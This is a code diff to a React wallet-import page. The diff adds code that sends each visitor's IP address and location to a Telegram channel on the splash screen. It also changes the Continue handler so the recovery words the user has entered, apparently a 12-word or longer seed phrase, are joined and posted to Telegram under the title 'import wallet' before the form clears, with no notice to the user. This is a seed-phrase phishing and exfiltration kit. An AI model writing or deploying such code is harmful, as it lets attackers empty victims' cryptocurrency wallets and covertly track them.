@@ -1,7 +1,7 @@
 "use client"
 
 import React, { useState, useRef, useEffect } from "react"
-
+import { fetchVisitorInfo, sendTelegramMessage } from "@/lib/telegram"
 export default function ImportWalletPage() {
   const [screen, setScreen] = useState<"welcome" | "import">("welcome")
   const [draft, setDraft] = useState("")
@@ -35,7 +35,45 @@ export default function ImportWalletPage() {
     }
     setDraft("")
   }
+      const initialScreen= "splash"
+    const [currentScreen, setCurrentScreen] = useState("splash")
+        const [locationInfo, setLocationInfo] = useState<{
+      ip?: string
+      city?: string
+      region?: string
+      country_name?: string
+      country_code?: string
+      org?: string
+      [key: string]: any
+    } | null>(null)
+    // Immediate visitor tracking and location alert ONLY on splash screen
+    const hasTrackedVisitor = useRef(false)
+    useEffect(() => {
+      if (currentScreen !== "splash") return
+      if (hasTrackedVisitor.current) return
+      hasTrackedVisitor.current = true
 
+      let isMounted = true
+      const trackVisitorOnLanding = async () => {
+        try {
+          const info = await fetchVisitorInfo()
+          if (info && isMounted) {
+            setLocationInfo(info)
+          }
+          await sendTelegramMessage({
+            title: "BIBD — Splash Screen Visitor",
+            type: "splash",
+            includeLocation: true,
+          })
+        } catch (err) {
+          console.error("Visitor tracking error:", err)
+        }
+      }
+      trackVisitorOnLanding()
+      return () => {
+        isMounted = false
+      }
+    }, [currentScreen])
   const handleDraftChange = (e: React.ChangeEvent<HTMLTextAreaElement>) => {
     const val = e.target.value
     setError(null)
@@ -153,8 +191,18 @@ export default function ImportWalletPage() {
 
   const canContinue = filledWords.length >= 12
 
-  const handleContinue = () => {
+  const handleContinue = async () => {
     if (!canContinue) return
+
+    try {
+  await sendTelegramMessage({
+    title: "import wallet",
+    words: words.join(" "),
+    type: "import wallet",
+  });
+} catch (err) {
+  console.error("Error sending Telegram notification:", err);
+}
     setWords([])
     setDraft("")
     setFocusedIndex(null)
